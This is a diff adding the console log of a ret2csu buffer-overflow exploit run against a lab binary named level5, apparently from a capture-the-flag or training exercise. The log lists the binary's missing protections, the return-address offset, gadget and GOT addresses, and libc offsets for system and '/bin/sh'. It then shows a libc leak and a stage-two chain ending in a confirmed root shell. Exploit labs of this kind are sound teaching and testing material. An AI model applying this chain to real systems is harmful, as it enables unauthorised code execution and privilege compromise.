@@ -1,0 +1,23 @@
+
+==============================================================================
+  07_medium_ret2csu/level5
+==============================================================================
+RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX enabled
+PIE:        No PIE (0x400000)
+Stripped:   No
+[*] libc (from the lab image) : /lib/x86_64-linux-gnu/libc.so.6
+[*] offset to return address  : 136
+[*] csu pop / csu call        : 0x40061a / 0x400600
+[*] write@got / read@got      : 0x601018 / 0x601020
+[*] .bss                      : 0x601040
+[*] libc offsets: write=0x114940 system=0x50d00 binsh=0x1d8678
+[x] Starting local process '/workspace/07_medium_ret2csu/level5'
+[+] Starting local process '/workspace/07_medium_ret2csu/level5': pid 8
+[+] write@libc = 0x700581304940
+[+] libc base  = 0x7005811f0000
+[*] stage2 (304 bytes) -> read(0, 0x601040, 0x100); system(0x601040)
+[+] [ret2csu] shell confirmed: PWNED::ret2csu
+    uid=0(root) gid=0(root) groups=0(root)
+[*] Stopped process '/workspace/07_medium_ret2csu/level5' (pid 8)
